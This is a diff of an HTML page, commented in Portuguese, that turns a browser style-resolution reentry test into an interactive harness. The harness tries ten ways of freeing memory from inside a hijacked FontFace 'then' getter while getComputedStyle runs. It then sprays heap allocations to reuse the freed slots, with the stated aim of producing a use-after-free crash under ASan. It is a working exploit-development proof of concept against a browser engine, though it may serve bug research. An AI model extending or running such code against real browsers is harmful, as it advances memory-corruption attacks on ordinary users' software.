@@ -1,95 +1,279 @@
-
 <!DOCTYPE html>
-<html>
+<html lang="pt-BR">
 <head>
 <meta charset="utf-8">
+<title>Style::Builder Reentry — UAF Variations</title>
+<style>
+  body { font-family: monospace; padding: 1em; background: #1e1e1e; color: #ddd; }
+  h1 { color: #fff; }
+  p { max-width: 60em; }
+  button {
+    display: block; margin: 0.35em 0; padding: 0.6em 1em; cursor: pointer;
+    background: #2a2a2a; color: #ddd; border: 1px solid #444;
+    border-radius: 4px; text-align: left; width: 34em; font-family: monospace;
+  }
+  button:hover { background: #3a3a3a; }
+  button.emphasis { background: #4a1a1a; border-color: #8a3a3a; font-weight: bold; }
+  button.emphasis:hover { background: #5a2a2a; }
+  #log {
+    white-space: pre-wrap; background: #0a0a0a; color: #eee; padding: 1em;
+    min-height: 250px; max-height: 600px; overflow-y: auto;
+    border: 1px solid #333; font-size: 12px;
+  }
+  .pass { color: #6f6; }
+  .fail { color: #f66; }
+  .info { color: #88c; }
+  .warn { color: #fc6; }
+</style>
 </head>
 <body>
-<div id="hidden" style="display:none"></div>
+<h1>Style::Builder Reentry — UAF Variation Tests</h1>
+<p>
+  Cada botão executa o mesmo gatilho do teste original
+  (<code>FontFace.prototype.then</code> disparado durante <code>getComputedStyle</code>),
+  mas varia a <b>ação de libertação de memória</b> executada dentro do getter.
+  O objetivo é transformar <code>FAIL: script ran during style resolution</code> num
+  <b>Use-After-Free</b> observável (idealmente, crash sob ASan).
+</p>
+
+<div id="buttons"></div>
+<pre id="log"></pre>
+
 <script>
-var target = document.createElement("p");
-var hidden = document.getElementById("hidden");
+'use strict';
 
-var family = "StyleBuilderReentryFace";
+const logEl = document.getElementById('log');
+let runCounter = 0;
 
-target.style.setProperty("font-family", family);
-target.style.setProperty("font-size", "19px");
-target.style.setProperty("column-gap", "1ch");
-target.style.setProperty("rotate", "2 2 2 1deg");
-
-hidden.appendChild(target);
-
-var reentered = false;
-
-var originalDescriptor =
-    Object.getOwnPropertyDescriptor(FontFace.prototype, "then");
-
-function mutate() {
-    try {
-        target.style.removeProperty("rotate");
-
-        var nested = getComputedStyle(target);
-
-        void nested.getPropertyValue("font-size");
-    } catch (e) {
-    }
+function log(msg, cls) {
+  const span = document.createElement('span');
+  if (cls) span.className = cls;
+  span.textContent = msg + '\n';
+  logEl.appendChild(span);
+  logEl.scrollTop = logEl.scrollHeight;
 }
 
-try {
+// ---------------------------------------------------------------------------
+// Variações. Todas partilham o gatilho original. Só muda a AÇÃO do getter.
+// ---------------------------------------------------------------------------
+const variations = [
+  {
+    name: "1. Baseline (original): attributeStyleMap.delete('rotate')",
+    query: "rotate",
+    action(target) {
+      target.attributeStyleMap.delete("rotate");
+    }
+  },
+  {
+    name: "2. removeProperty('rotate') — remove o valor em uso",
+    query: "rotate",
+    action(target) {
+      target.style.removeProperty("rotate");
+    }
+  },
+  {
+    name: "3. removeProperty('column-gap') — outra prop do cascade",
+    query: "column-gap",
+    action(target) {
+      target.style.removeProperty("column-gap");
+    }
+  },
+  {
+    name: "4. removeProperty('font-family') — remove a origem da fonte",
+    query: "rotate",
+    action(target) {
+      target.style.removeProperty("font-family");
+    }
+  },
+  {
+    name: "5. cssText = '' — limpa todos os estilos inline",
+    query: "rotate",
+    action(target) {
+      target.style.cssText = "";
+    }
+  },
+  {
+    name: "6. target.remove() — destrói o nó em resolução",
+    query: "rotate",
+    action(target) {
+      target.remove();
+    }
+  },
+  {
+    name: "7. Desabilitar todas as folhas de estilo",
+    query: "rotate",
+    action(target) {
+      for (const ss of document.styleSheets) {
+        try { ss.disabled = true; } catch (e) {}
+      }
+    }
+  },
+  {
+    name: "8. document.fonts.delete(face) — remove o FontFace",
+    query: "rotate",
+    action(target, face) {
+      try { document.fonts.delete(face); } catch (e) {}
+    }
+  },
+  {
+    name: "9. Combinado: cssText='' + fonts.delete + target.remove",
+    query: "rotate",
+    action(target, face) {
+      target.style.cssText = "";
+      try { document.fonts.delete(face); } catch (e) {}
+      target.remove();
+    }
+  },
+  {
+    name: "10. Combinado: desabilitar sheets + target.remove",
+    query: "rotate",
+    action(target) {
+      for (const ss of document.styleSheets) {
+        try { ss.disabled = true; } catch (e) {}
+      }
+      target.remove();
+    }
+  },
+];
+
+// ---------------------------------------------------------------------------
+// Executor de uma variação
+// ---------------------------------------------------------------------------
+async function runVariation(v, idx) {
+  const id = ++runCounter;
+  log(`\n────────────────────────────────────────`, 'info');
+  log(`[${idx}] ${v.name}`, 'info');
+
+  // Limpa alvo anterior
+  let target = document.getElementById("uaf-target");
+  if (target) target.remove();
+
+  const faceName = `StyleBuilderReentryFace_${id}`;
+
+  target = document.createElement("p");
+  target.id = "uaf-target";
+  target.style.setProperty("font-family", faceName);
+  target.style.setProperty("font-size", "19px");
+  target.style.setProperty("column-gap", "1ch");
+  target.style.setProperty("rotate", "2 2 2 1deg");
+  target.textContent = "uaf-test";
+  document.body.appendChild(target);
+
+  let insideGCS = false;
+  let reentered = false;
+  let reenteredDuringStyle = false;
+  let actionRan = false;
+  let actionError = null;
+
+  const origThen = Object.getOwnPropertyDescriptor(FontFace.prototype, "then");
+  let face = null;
+
+  try {
     Object.defineProperty(FontFace.prototype, "then", {
-        configurable: true,
-
-        get: function() {
-            if (!reentered) {
-                reentered = true;
-                mutate();
-            }
-
-            return undefined;
+      configurable: true,
+      get() {
+        if (!reentered) {
+          reentered = true;
+          reenteredDuringStyle = insideGCS;
+          if (insideGCS) {
+            actionRan = true;
+            try { v.action(target, face); }
+            catch (e) { actionError = e; }
+          }
         }
+        return undefined;
+      },
     });
 
-    var face = new FontFace(
-        family,
-        'local("Helvetica")'
-    );
-
+    face = new FontFace(faceName, 'local("Helvetica")');
     document.fonts.add(face);
-
     void face.loaded;
 
-    var result = getComputedStyle(target)
-        .getPropertyValue("rotate");
+    // Força resolução de estilo
+    insideGCS = true;
+    try {
+      getComputedStyle(target).getPropertyValue(v.query);
+    } catch (e) {
+      log(`getComputedStyle lançou: ${e.message}`, 'fail');
+    }
+    insideGCS = false;
 
-    void result;
+    // Aguarda a promise de fonte resolver e o getter disparar
+    await new Promise(resolve => {
+      let turns = 100;
+      (function wait() {
+        if (reentered || turns-- <= 0) { resolve(); return; }
+        setTimeout(wait, 0);
+      })();
+    });
 
-} catch (e) {
-}
+    // Pós-ação: alocar memória para tentar reusar slots libertados
+    // (um UAF nativo costuma ser detetado por ASan quando a memória é reusada)
+    for (let i = 0; i < 50000; i++) {
+      const tmp = { idx: i, str: "AAAAAAAAAAAAAAAAAAAAAAAA" + i };
+      if (tmp.idx < 0) log(tmp.str);
+    }
 
-function finish() {
-    if (originalDescriptor) {
-        Object.defineProperty(
-            FontFace.prototype,
-            "then",
-            originalDescriptor
-        );
+    if (!reentered) {
+      log(`INCONCLUSIVO: getter 'then' nunca disparou`, 'warn');
+    } else if (!reenteredDuringStyle) {
+      log(`NÃO-REENTRANTE: getter disparou DEPOIS da resolução de estilo`, 'warn');
     } else {
-        delete FontFace.prototype.then;
+      log(`REENTRÂNCIA ATINGIDA: script rodou durante resolução de estilo`, 'fail');
+      log(`Ação executada durante resolução de estilo: ${actionRan}`, 'info');
+      if (actionError) log(`Ação lançou: ${actionError.message}`, 'warn');
+      log(`Se não houve crash, reexecute sob ASan para detetar o UAF.`, 'info');
     }
-
-    hidden.removeChild(target);
+  } catch (e) {
+    log(`Erro inesperado: ${e}`, 'fail');
+  } finally {
+    // Restaura then original
+    if (origThen) {
+      Object.defineProperty(FontFace.prototype, "then", origThen);
+    } else {
+      try { delete FontFace.prototype.then; } catch (e) {}
+    }
+    if (face) { try { document.fonts.delete(face); } catch (e) {} }
+    for (const ss of document.styleSheets) {
+      try { ss.disabled = false; } catch (e) {}
+    }
+    if (target && target.parentNode) target.remove();
+  }
 }
 
-(function waitForReentry(turnsLeft) {
-    if (reentered || turnsLeft <= 0) {
-        finish();
-        return;
-    }
+// ---------------------------------------------------------------------------
+// UI
+// ---------------------------------------------------------------------------
+const buttonsDiv = document.getElementById("buttons");
+const buttons = [];
 
-    setTimeout(function() {
-        waitForReentry(turnsLeft - 1);
-    }, 0);
-})(50);
+variations.forEach((v, idx) => {
+  const btn = document.createElement("button");
+  btn.textContent = v.name;
+  btn.onclick = () => runVariation(v, idx + 1);
+  buttonsDiv.appendChild(btn);
+  buttons.push({ btn, v, idx: idx + 1 });
+});
+
+const runAllBtn = document.createElement("button");
+runAllBtn.textContent = "▶  Executar TODAS as variações (sequencial)";
+runAllBtn.className = "emphasis";
+runAllBtn.onclick = async () => {
+  for (const { v, idx } of buttons) {
+    await runVariation(v, idx);
+    await new Promise(r => setTimeout(r, 100));
+  }
+  log(`\n═══ Fim da execução sequencial ═══`, 'info');
+};
+buttonsDiv.appendChild(runAllBtn);
+
+const cleanBtn = document.createElement("button");
+cleanBtn.textContent = "🗑  Limpar log";
+cleanBtn.onclick = () => { logEl.textContent = ""; };
+buttonsDiv.appendChild(cleanBtn);
+
+log("Pronto. Clique numa variação ou em 'Executar TODAS'.", 'info');
+log("Cada variação isola o estado (restaura FontFace.prototype.then).", 'info');
 </script>
 </body>
 </html>
